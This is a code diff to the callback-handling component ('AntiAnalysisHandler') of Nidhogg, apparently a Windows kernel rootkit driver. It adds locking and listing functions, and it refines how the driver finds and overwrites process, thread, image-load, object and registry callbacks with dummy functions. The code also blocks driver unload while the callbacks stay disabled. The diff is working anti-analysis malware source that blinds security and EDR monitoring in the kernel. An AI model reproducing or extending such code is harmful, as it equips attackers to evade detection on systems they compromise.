@@ -1,9 +1,22 @@
 #include "pch.h"
 #include "AntiAnalysisHandler.h"
+#include "Nidhogg.h"
 
+/*
+* Description:
+* AntiAnalysisHandler initializes the callback lists and serializes callback changes.
+*
+* Parameters:
+* There are no parameters.
+*
+* Returns:
+* There is no return value.
+*/
 _IRQL_requires_max_(APC_LEVEL)
 AntiAnalysisHandler::AntiAnalysisHandler() {
 	prevEtwTiValue = 0;
+	callbackUnloadStarted = false;
+	callbackChangeLock.Init();
 
 	if (!InitializeList(&psRoutines))
 		ExRaiseStatus(STATUS_INSUFFICIENT_RESOURCES);
@@ -32,6 +45,60 @@ AntiAnalysisHandler::~AntiAnalysisHandler() {
 	FreeVirtualMemory(obCallbacks.Items);
 	ClearList<CallbackList, DisabledKernelCallback>(&cmCallbacks, callbackCleaner);
 	FreeVirtualMemory(cmCallbacks.Items);
+}
+
+/*
+* Description:
+* ListDisabledCallbacks copies the type and original address of each disabled callback.
+*
+* Parameters:
+* @callbacks    [_Inout_ IoctlDisabledCallbackList*] -- Output header and entries.
+* @capacity     [_In_ SIZE_T] -- Number of entries the output buffer can hold.
+* @bytesWritten [_Out_ SIZE_T*] -- Bytes returned in the output buffer.
+*
+* Returns:
+* @status [NTSTATUS] -- Success or an error. If capacity is insufficient, success
+*                       returns only the header with the required entry count.
+*/
+_IRQL_requires_max_(APC_LEVEL)
+NTSTATUS AntiAnalysisHandler::ListDisabledCallbacks(_Inout_ IoctlDisabledCallbackList* callbacks,
+	_In_ SIZE_T capacity, _Out_ SIZE_T* bytesWritten) {
+	if (!callbacks || !bytesWritten)
+		return STATUS_INVALID_PARAMETER;
+
+	const SIZE_T headerSize = FIELD_OFFSET(IoctlDisabledCallbackList, Callbacks);
+	*bytesWritten = 0;
+
+	AutoLock obLock(obCallbacks.Lock);
+	AutoLock psLock(psRoutines.Lock);
+	AutoLock cmLock(cmCallbacks.Lock);
+	CallbackList* lists[] = { &obCallbacks, &psRoutines, &cmCallbacks };
+	SIZE_T count = 0;
+
+	for (CallbackList* list : lists) {
+		if (list->Count > static_cast<SIZE_T>(-1) - count)
+			return STATUS_INTEGER_OVERFLOW;
+		count += list->Count;
+	}
+
+	callbacks->Count = count;
+	*bytesWritten = headerSize;
+	if (capacity < count)
+		return STATUS_SUCCESS;
+
+	SIZE_T index = 0;
+	for (CallbackList* list : lists) {
+		for (PLIST_ENTRY current = list->Items->Flink; current != list->Items; current = current->Flink) {
+			const auto item = CONTAINING_RECORD(current, DisabledKernelCallback, Entry);
+			callbacks->Callbacks[index].Type = item->Type;
+			callbacks->Callbacks[index].CallbackAddress = item->CallbackAddress;
+			++index;
+		}
+	}
+
+	callbacks->Count = index;
+	*bytesWritten = headerSize + index * sizeof(IoctlDisabledCallbackEntry);
+	return STATUS_SUCCESS;
 }
 
 /*
@@ -121,16 +188,17 @@ NTSTATUS AntiAnalysisHandler::EnableDisableEtwTI(_In_ bool enable) {
 
 /*
 * Description:
-* RestoreObCallback is responsible to restoring a certain callback from the callback list.
+* RestoreCallback restores a disabled callback to its registered list.
 *
 * Parameters:
-* @callback [_In_ IoctlKernelCallback&] -- Callback to remove.
+* @callback [_In_ IoctlKernelCallback&] -- Callback to restore.
 *
 * Returns:
 * @status   [NTSTATUS]					-- Whether successfuly restored or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS AntiAnalysisHandler::RestoreCallback(_In_ IoctlKernelCallback& callback) {
+	AutoLock changeLock(callbackChangeLock);
 	DisabledKernelCallback* callbackEntry = nullptr;
 
 	__try {
@@ -142,7 +210,11 @@ NTSTATUS AntiAnalysisHandler::RestoreCallback(_In_ IoctlKernelCallback& callback
 
 	if (!callbackEntry)
 		return STATUS_NOT_FOUND;
-	return RestoreCallback(callbackEntry);
+	NTSTATUS status = RestoreCallback(callbackEntry);
+	if (NT_SUCCESS(status) && !Features.FltEnabled &&
+		!psRoutines.Count && !obCallbacks.Count && !cmCallbacks.Count)
+		NidhoggDriverObject->DriverUnload = NidhoggUnload;
+	return status;
 }
 
 /*
@@ -150,7 +222,7 @@ NTSTATUS AntiAnalysisHandler::RestoreCallback(_In_ IoctlKernelCallback& callback
 * RestoreObCallback is responsible to restoring a certain callback from the callback list.
 *
 * Parameters:
-* @callback [_Inout_ DisabledKernelCallback*] -- Callback to remove.
+* @callback [_Inout_ DisabledKernelCallback*] -- Callback to restore.
 *
 * Returns:
 * @status   [NTSTATUS]						  -- Whether successfuly restored or not.
@@ -213,12 +285,12 @@ NTSTATUS AntiAnalysisHandler::RestoreCallback(_Inout_ DisabledKernelCallback* ca
 			replacedFunction = reinterpret_cast<ULONG64>(LoadImageNotifyDummyFunction);
 			break;
 		}
-		status = ListAndReplacePsNotifyRoutines(nullptr, replacedFunction, callback->CallbackAddress);
+		status = ListAndReplacePsNotifyRoutines(&routines, callback->CallbackAddress, replacedFunction);
 	}
 	else if (callback->Type == CmRegistryType) {
 		IoctlCallbackList<CmCallback> callbacks{};
 		ULONG64 replacedFunction = reinterpret_cast<ULONG64>(RegistryCallbackDummyFunction);
-		status = ListAndReplaceRegistryCallbacks(nullptr, replacedFunction, callback->CallbackAddress);
+		status = ListAndReplaceRegistryCallbacks(nullptr, callback->CallbackAddress, replacedFunction);
 	}
 
 	if (NT_SUCCESS(status))
@@ -238,7 +310,18 @@ NTSTATUS AntiAnalysisHandler::RestoreCallback(_Inout_ DisabledKernelCallback* ca
 */
 _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback) {
-	DisabledKernelCallback callbackEntry = { 0 };
+	if (!callback.CallbackAddress || callback.Type > CmRegistryType)
+		return STATUS_INVALID_PARAMETER;
+	AutoLock changeLock(callbackChangeLock);
+	if (callbackUnloadStarted || NidhoggTeardownStarted)
+		return STATUS_DEVICE_NOT_READY;
+	if (FindCallback(callback))
+		return STATUS_OBJECT_NAME_COLLISION;
+	DisabledKernelCallback* callbackEntry = AllocateMemory<DisabledKernelCallback*>(sizeof(DisabledKernelCallback));
+	if (!callbackEntry)
+		return STATUS_INSUFFICIENT_RESOURCES;
+	callbackEntry->CallbackAddress = callback.CallbackAddress;
+	callbackEntry->Type = callback.Type;
 	NTSTATUS status = STATUS_NOT_FOUND;
 
 	if (callback.Type == ObProcessType || callback.Type == ObThreadType) {
@@ -269,9 +352,7 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 				}
 
 				if (operationAddress) {
-					callbackEntry.CallbackAddress = callback.CallbackAddress;
-					callbackEntry.CallbackEntry = reinterpret_cast<ULONG64>(currentObjectCallback->Entry);
-					callbackEntry.Type = callback.Type;
+					callbackEntry->CallbackEntry = reinterpret_cast<ULONG64>(currentObjectCallback->Entry);
 					status = STATUS_SUCCESS;
 					break;
 				}
@@ -284,6 +365,7 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 	else if (callback.Type >= PsCreateProcessTypeEx && callback.Type <= PsImageLoadType) {
 		IoctlCallbackList<PsRoutine> routines{};
 		ULONG64 replacerFunction = 0;
+		routines.Type = callback.Type;
 
 		switch (callback.Type) {
 		case PsCreateProcessType:
@@ -301,22 +383,61 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 			break;
 		}
 
-		status = ListAndReplacePsNotifyRoutines(nullptr, replacerFunction, callback.CallbackAddress);
-		callbackEntry.CallbackAddress = callback.CallbackAddress;
-		callbackEntry.Type = callback.Type;
+		status = ListAndReplacePsNotifyRoutines(&routines, replacerFunction, callback.CallbackAddress);
 	}
 	else if (callback.Type == CmRegistryType) {
 		IoctlCallbackList<CmCallback> callbacks{};
 		ULONG64 replacerFunction = reinterpret_cast<ULONG64>(RegistryCallbackDummyFunction);
 
 		status = ListAndReplaceRegistryCallbacks(nullptr, replacerFunction, callback.CallbackAddress);
-		callbackEntry.CallbackAddress = callback.CallbackAddress;
-		callbackEntry.Type = callback.Type;
 	}
 
-	if (NT_SUCCESS(status))
-		status = AddCallback(callbackEntry) ? STATUS_SUCCESS : STATUS_UNSUCCESSFUL;
+	if (NT_SUCCESS(status)) {
+		CallbackList* list = (callback.Type == ObProcessType || callback.Type == ObThreadType) ? &obCallbacks :
+			callback.Type == CmRegistryType ? &cmCallbacks : &psRoutines;
+		AddEntry<CallbackList, DisabledKernelCallback>(list, callbackEntry);
+		if (!Features.FltEnabled)
+			NidhoggDriverObject->DriverUnload = nullptr;
+	}
+	else
+		FreeVirtualMemory(callbackEntry);
 	return status;
+}
+
+/*
+* Description:
+* PrepareCallbackUnload restores every disabled callback before the driver can unload.
+*
+* Parameters:
+* There are no parameters.
+*
+* Returns:
+* @status [NTSTATUS] -- Restoration status; failure leaves unloading disabled.
+*/
+_IRQL_requires_(PASSIVE_LEVEL)
+NTSTATUS AntiAnalysisHandler::PrepareCallbackUnload() {
+	AutoLock changeLock(callbackChangeLock);
+	callbackUnloadStarted = true;
+	CallbackList* lists[] = { &psRoutines, &obCallbacks, &cmCallbacks };
+	for (CallbackList* list : lists) {
+		while (list->Count) {
+			DisabledKernelCallback* entry = nullptr;
+			{
+				AutoLock listLock(list->Lock);
+				if (IsListEmpty(list->Items)) {
+					callbackUnloadStarted = false;
+					return STATUS_DATA_ERROR;
+				}
+				entry = CONTAINING_RECORD(list->Items->Flink, DisabledKernelCallback, Entry);
+			}
+			NTSTATUS status = RestoreCallback(entry);
+			if (!NT_SUCCESS(status)) {
+				callbackUnloadStarted = false;
+				return status;
+			}
+		}
+	}
+	return STATUS_SUCCESS;
 }
 
 /*
@@ -330,8 +451,8 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 * @NTSTATUS													 -- Whether successfuly listed or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS AntiAnalysisHandler::ListRegistryCallbacks(_Inout_ IoctlCallbackList<CmCallback>* callbacks) {
-	return ListAndReplaceRegistryCallbacks(callbacks);
+NTSTATUS AntiAnalysisHandler::ListRegistryCallbacks(_Inout_ IoctlCallbackList<CmCallback>* callbacks, _In_ KPROCESSOR_MODE outputMode) {
+	return ListAndReplaceRegistryCallbacks(callbacks, 0, 0, outputMode);
 }
 
 /*
@@ -349,7 +470,7 @@ NTSTATUS AntiAnalysisHandler::ListRegistryCallbacks(_Inout_ IoctlCallbackList<Cm
 _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlCallbackList<CmCallback>* callbacks,
 	_In_opt_ ULONG64 replacerFunction, 
-	_In_opt_ ULONG64 replacedFunction) {
+	_In_opt_ ULONG64 replacedFunction, _In_ KPROCESSOR_MODE outputMode) {
 	MemoryGuard guard;
 	NTSTATUS status = STATUS_SUCCESS;
 	PCM_CALLBACK currentCallback = NULL;
@@ -465,12 +586,13 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 	if (callbacks && callbacks->Callbacks) {
 		if (!guard.GuardMemory(callbacks->Callbacks, 
 			*cmCallbacks.sigCallbackListCount * sizeof(CmCallback), 
-			UserMode)) {
+			outputMode)) {
 			ExReleasePushLockExclusiveEx(&cmCallbacks.sigCallbackListLock, 0);
 			return STATUS_INVALID_ADDRESS;
 		}
 	}
 	currentCallback = reinterpret_cast<PCM_CALLBACK>(cmCallbacks.sigCallbackList);
+	bool replaced = false;
 
 	do {
 		if (currentCallback->Function == 0) {
@@ -478,21 +600,23 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 			continue;
 		}
 
-		if (replacedFunction == currentCallback->Function) {
+		if (replacedFunction && replacedFunction == currentCallback->Function) {
 			currentCallback->Function = replacerFunction;
+			replaced = true;
 			break;
 		}
 
 		if (callbacks) {
 			if (callbacks->Callbacks) {
-				callbacks->Callbacks[callbacksIndex].CallbackAddress = currentCallback->Function;
-				callbacks->Callbacks[callbacksIndex].Context = currentCallback->Context;
+				CmCallback output{};
+				output.CallbackAddress = currentCallback->Function;
+				output.Context = currentCallback->Context;
 
 				__try {
-					driverName = MatchCallback(reinterpret_cast<PVOID>(callbacks->Callbacks[callbacksIndex].CallbackAddress));
+					driverName = MatchCallback(reinterpret_cast<PVOID>(output.CallbackAddress));
 
 					if (driverName) {
-						err = strcpy_s(callbacks->Callbacks[callbacksIndex].DriverName, driverName);
+						err = strcpy_s(output.DriverName, driverName);
 						FreeVirtualMemory(driverName);
 
 						if (err != 0) {
@@ -505,6 +629,9 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 					status = GetExceptionCode();
 					break;
 				}
+				status = WriteProcessMemory(&output, PsGetCurrentProcess(),
+					&callbacks->Callbacks[callbacksIndex], sizeof(output), KernelMode, false, false);
+				if (!NT_SUCCESS(status)) break;
 			}
 			callbacksIndex++;
 		}
@@ -513,7 +640,7 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 	} while (static_cast<PVOID>(currentCallback) != cmCallbacks.sigCallbackList);
 
 	ExReleasePushLockExclusiveEx(&cmCallbacks.sigCallbackListLock, 0);
-	return status;
+	return replacedFunction && !replaced ? STATUS_NOT_FOUND : status;
 }
 
 /*
@@ -527,8 +654,8 @@ NTSTATUS AntiAnalysisHandler::ListAndReplaceRegistryCallbacks(_Inout_opt_ IoctlC
 * @NTSTATUS													-- Whether successfuly listed or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS AntiAnalysisHandler::ListPsNotifyRoutines(_Inout_ IoctlCallbackList<PsRoutine>* callbacks) {
-	return ListAndReplacePsNotifyRoutines(callbacks);
+NTSTATUS AntiAnalysisHandler::ListPsNotifyRoutines(_Inout_ IoctlCallbackList<PsRoutine>* callbacks, _In_ KPROCESSOR_MODE outputMode) {
+	return ListAndReplacePsNotifyRoutines(callbacks, 0, 0, outputMode);
 }
 
 /*
@@ -536,7 +663,7 @@ NTSTATUS AntiAnalysisHandler::ListPsNotifyRoutines(_Inout_ IoctlCallbackList<PsR
 * ListPsNotifyRoutines is responsible to list all registered PsNotify routines.
 *
 * Parameters:
-* @callbacks		[_Inout_opt_ IoctlCallbackList<PsRoutine>*] -- All callbacks as list.
+* @callbacks		[_Inout_ IoctlCallbackList<PsRoutine>*] -- Callback type and optional listing output.
 * @replacerFunction [_In_opt_ ULONG64]							-- Function to replace with.
 * @replacedFunction [_In_opt_ ULONG64]							-- Function to be replaced.
 *
@@ -544,9 +671,9 @@ NTSTATUS AntiAnalysisHandler::ListPsNotifyRoutines(_Inout_ IoctlCallbackList<PsR
 * @status			[NTSTATUS]									-- Whether successfuly listed or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCallbackList<PsRoutine>* callbacks,
+NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_ IoctlCallbackList<PsRoutine>* callbacks,
 	_In_opt_ ULONG64 replacerFunction, 
-	_In_opt_ ULONG64 replacedFunction) {
+	_In_opt_ ULONG64 replacedFunction, _In_ KPROCESSOR_MODE outputMode) {
 	MemoryGuard guard;
 	NTSTATUS status = STATUS_SUCCESS;
 	PVOID searchedRoutineAddress = NULL;
@@ -558,11 +685,11 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 	errno_t err = 0;
 	char* driverName = nullptr;
 	Pattern listSignature = { 0 };
-	listSignature.Versions = { WIN_1507, WIN_11_25H2 };
+	listSignature.Versions = { WIN_1507, WIN_11_26H2 };
 	listSignature.Reversed = false;
 	listSignature.Wildcard = 0xCC;
 
-	if (!callbacks && (replacerFunction == 0 || replacedFunction == 0))
+	if (!callbacks || ((replacerFunction == 0) != (replacedFunction == 0)))
 		return STATUS_INVALID_PARAMETER;
 
 	switch (callbacks->Type) {
@@ -662,14 +789,14 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 		return status;
 	}
 
-	if (callbacks && callbacks->Count != routinesCount) {
+	if (!replacedFunction && callbacks->Count != routinesCount) {
 		callbacks->Count = routinesCount;
 		return status;
 	}
-	if (callbacks && callbacks->Callbacks) {
-		status = ProbeAddress(callbacks->Callbacks, 
+	if (!replacedFunction && callbacks->Callbacks) {
+		status = outputMode == UserMode ? ProbeAddress(callbacks->Callbacks,
 			routinesCount * sizeof(PsRoutine),
-			__alignof(PsRoutine*));
+			__alignof(PsRoutine*)) : STATUS_SUCCESS;
 
 		if (!NT_SUCCESS(status)) {
 			callbacks->Count = routinesCount;
@@ -677,43 +804,49 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 		}
 		if (!guard.GuardMemory(callbacks->Callbacks,
 			routinesCount * sizeof(PsRoutine), 
-			UserMode)) {
+			outputMode)) {
 			return STATUS_INSUFFICIENT_RESOURCES;
 		}
 	}
 
+	bool replaced = false;
 	for (ULONG i = 0; i < routinesCount; i++) {
 		currentRoutineAddress = routinesList[i];
 		currentRoutineAddress &= ROUTINE_MASK;
 		currentRoutine = reinterpret_cast<PPS_ROUTINE>(currentRoutineAddress);
 
-		if (currentRoutine->RoutineAddress == replacedFunction) {
+		if (replacedFunction && currentRoutine->RoutineAddress == replacedFunction) {
 			currentRoutine->RoutineAddress = replacerFunction;
+			replaced = true;
 			break;
 		}
 
-		if (callbacks && callbacks->Callbacks) {
-			callbacks->Callbacks[i].CallbackAddress = currentRoutine->RoutineAddress;
+		if (!replacedFunction && callbacks->Callbacks) {
+			PsRoutine output{};
+			output.CallbackAddress = currentRoutine->RoutineAddress;
 
 			__try {
-				driverName = MatchCallback(reinterpret_cast<PVOID>(callbacks->Callbacks[i].CallbackAddress));
+				driverName = MatchCallback(reinterpret_cast<PVOID>(output.CallbackAddress));
 			}
 			__except (EXCEPTION_EXECUTE_HANDLER) {
 				status = GetExceptionCode();
 				break;
 			}
-			err = strcpy_s(callbacks->Callbacks[i].DriverName, driverName);
+			err = strcpy_s(output.DriverName, driverName);
 			FreeVirtualMemory(driverName);
 
 			if (err != 0) {
 				status = STATUS_ABANDONED;
 				break;
 			}
+			status = WriteProcessMemory(&output, PsGetCurrentProcess(),
+				&callbacks->Callbacks[i], sizeof(output), KernelMode, false, false);
+			if (!NT_SUCCESS(status)) break;
 		}
 	}
 
 	callbacks->Count = routinesCount;
-	return status;
+	return replacedFunction && !replaced ? STATUS_NOT_FOUND : status;
 }
 
 /*
@@ -727,14 +860,15 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 * @status	 [NTSTATUS]								  -- Whether successfuly listed or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS AntiAnalysisHandler::ListObCallbacks(_Inout_ IoctlCallbackList<ObCallback>* callbacks) {
+NTSTATUS AntiAnalysisHandler::ListObCallbacks(_Inout_ IoctlCallbackList<ObCallback>* callbacks, _In_ KPROCESSOR_MODE outputMode) {
 	NTSTATUS status = STATUS_SUCCESS;
 	PFULL_OBJECT_TYPE objectType = NULL;
 	char* driverName = nullptr;
 	errno_t err = 0;
 	ULONG index = 0;
 
-	auto CopyDriverName = [&](_In_ POB_CALLBACK_ENTRY currentObjectCallback, _In_ bool isPreCallback) {
+	auto CopyDriverName = [&](_In_ POB_CALLBACK_ENTRY currentObjectCallback,
+		_In_ bool isPreCallback, _Inout_ ObCallback& output) {
 		__try {
 			if (isPreCallback)
 				driverName = MatchCallback(currentObjectCallback->PreOperation);
@@ -745,7 +879,7 @@ NTSTATUS AntiAnalysisHandler::ListObCallbacks(_Inout_ IoctlCallbackList<ObCallba
 			status = GetExceptionCode();
 			return status;
 		}
-		err = strcpy_s(callbacks->Callbacks[index].DriverName, driverName);
+		err = strcpy_s(output.DriverName, driverName);
 		FreeVirtualMemory(driverName);
 
 		if (err != 0)
@@ -769,45 +903,49 @@ NTSTATUS AntiAnalysisHandler::ListObCallbacks(_Inout_ IoctlCallbackList<ObCallba
 		return status;
 
 	ExAcquirePushLockExclusive(reinterpret_cast<PULONG_PTR>(&objectType->TypeLock));
-	POB_CALLBACK_ENTRY currentObjectCallback = reinterpret_cast<POB_CALLBACK_ENTRY>(&objectType->CallbackList);
+	POB_CALLBACK_ENTRY currentObjectCallback = reinterpret_cast<POB_CALLBACK_ENTRY>(objectType->CallbackList.Flink);
 
 	if (callbacks->Count == 0) {
-		do {
+		while (static_cast<PVOID>(currentObjectCallback) != static_cast<PVOID>(&objectType->CallbackList)) {
 			if (currentObjectCallback->Enabled) {
 				if (currentObjectCallback->PostOperation || currentObjectCallback->PreOperation)
 					callbacks->Count++;
 			}
 			currentObjectCallback = reinterpret_cast<POB_CALLBACK_ENTRY>(currentObjectCallback->CallbackList.Flink);
-		} while (static_cast<PVOID>(currentObjectCallback) != static_cast<PVOID>(&objectType->CallbackList));
+		}
 	}
 	else {
-		MemoryGuard guard(callbacks->Callbacks, static_cast<ULONG>(callbacks->Count * sizeof(ObCallback)), UserMode);
+		MemoryGuard guard(callbacks->Callbacks, static_cast<ULONG>(callbacks->Count * sizeof(ObCallback)), outputMode);
 
 		if (!guard.IsValid()) {
 			ExReleasePushLockExclusive(reinterpret_cast<PULONG_PTR>(&objectType->TypeLock));
 			return STATUS_INSUFFICIENT_RESOURCES;
 		}
-		do {
+		while (index != callbacks->Count &&
+			static_cast<PVOID>(currentObjectCallback) != static_cast<PVOID>(&objectType->CallbackList)) {
 			if (currentObjectCallback->Enabled) {
+				ObCallback output{};
 				if (currentObjectCallback->PostOperation) {
-					status = CopyDriverName(currentObjectCallback, false);
+					status = CopyDriverName(currentObjectCallback, false, output);
 
 					if (!NT_SUCCESS(status))
 						break;
-					callbacks->Callbacks[index].PostOperation = currentObjectCallback->PostOperation;
+					output.PostOperation = currentObjectCallback->PostOperation;
 				}
 				if (currentObjectCallback->PreOperation) {
-					status = CopyDriverName(currentObjectCallback, true);
+					status = CopyDriverName(currentObjectCallback, true, output);
 
 					if (!NT_SUCCESS(status))
 						break;
-					callbacks->Callbacks[index].PreOperation = currentObjectCallback->PreOperation;
+					output.PreOperation = currentObjectCallback->PreOperation;
 				}
+				status = WriteProcessMemory(&output, PsGetCurrentProcess(),
+					&callbacks->Callbacks[index], sizeof(output), KernelMode, false, false);
+				if (!NT_SUCCESS(status)) break;
 				index++;
 			}
 			currentObjectCallback = reinterpret_cast<POB_CALLBACK_ENTRY>(currentObjectCallback->CallbackList.Flink);
-		} while (index != callbacks->Count &&
-			static_cast<PVOID>(currentObjectCallback) != static_cast<PVOID>(&objectType->CallbackList));
+		}
 	}
 
 	ExReleasePushLockExclusive(reinterpret_cast<PULONG_PTR>(&objectType->TypeLock));
@@ -883,52 +1021,6 @@ char* AntiAnalysisHandler::MatchCallback(_In_ PVOID callack) {
 		ExRaiseStatus(status);
 	}
 	return driverName;
-}
-
-/*
-* Description:
-* AddCallback is responsible for adding a disabled callback to the list of disabled callbacks.
-*
-* Parameters:
-* @Callback	  [_In_ DisabledKernelCallback&] -- Callback to add.
-*
-* Returns:
-* @bool										 -- True if succeeded else false.
-*/
-_IRQL_requires_max_(APC_LEVEL)
-bool AntiAnalysisHandler::AddCallback(_In_ DisabledKernelCallback& callback) {
-	if (callback.CallbackAddress == 0 || callback.Type > CmRegistryType)
-		return false;
-	DisabledKernelCallback* entry = FindCallback(callback);
-
-	if (entry)
-		return false;
-
-	entry = AllocateMemory<DisabledKernelCallback*>(sizeof(DisabledKernelCallback));
-
-	if (!entry)
-		return false;
-	entry->CallbackAddress = callback.CallbackAddress;
-	entry->CallbackEntry = callback.CallbackEntry;
-	entry->Type = callback.Type;
-
-	switch (entry->Type) {
-	case ObProcessType:
-	case ObThreadType:
-		AddEntry<CallbackList, DisabledKernelCallback>(&obCallbacks, entry);
-		break;
-	case PsCreateProcessType:
-	case PsCreateProcessTypeEx:
-	case PsCreateThreadType:
-	case PsCreateThreadTypeNonSystemThread:
-	case PsImageLoadType:
-		AddEntry<CallbackList, DisabledKernelCallback>(&psRoutines, entry);
-		break;
-	case CmRegistryType:
-		AddEntry<CallbackList, DisabledKernelCallback>(&cmCallbacks, entry);
-		break;
-	}
-	return true;
 }
 
 /*
